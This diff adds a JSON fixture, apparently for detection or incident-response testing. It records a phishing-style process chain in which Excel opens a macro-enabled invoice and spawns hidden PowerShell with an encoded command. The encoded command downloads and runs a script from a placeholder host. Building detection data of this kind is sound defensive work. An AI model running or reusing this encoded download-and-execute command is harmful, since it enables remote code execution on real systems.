@@ -1,0 +1,31 @@
+{
+  "nodes": [
+    {
+      "process_id": 4316,
+      "parent_process_id": null,
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "image": "explorer.exe",
+      "command_line": "C:\\Windows\\explorer.exe",
+      "suspicious": false
+    },
+    {
+      "process_id": 4820,
+      "parent_process_id": 4316,
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "image": "EXCEL.EXE",
+      "command_line": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE C:\\Users\\noor.khaled\\Downloads\\Invoice_May2026.xlsm",
+      "suspicious": true
+    },
+    {
+      "process_id": 5152,
+      "parent_process_id": 4820,
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "image": "powershell.exe",
+      "command_line": "powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBlAHgAYQBtAHAAbABlAC0AdQBwAGQAYQB0AGUALgB0AGUAcwB0AC8AcwB0AGEAZwBlAC4AcABzADEAJwApAA==",
+      "suspicious": true
+    }
+  ]
+}
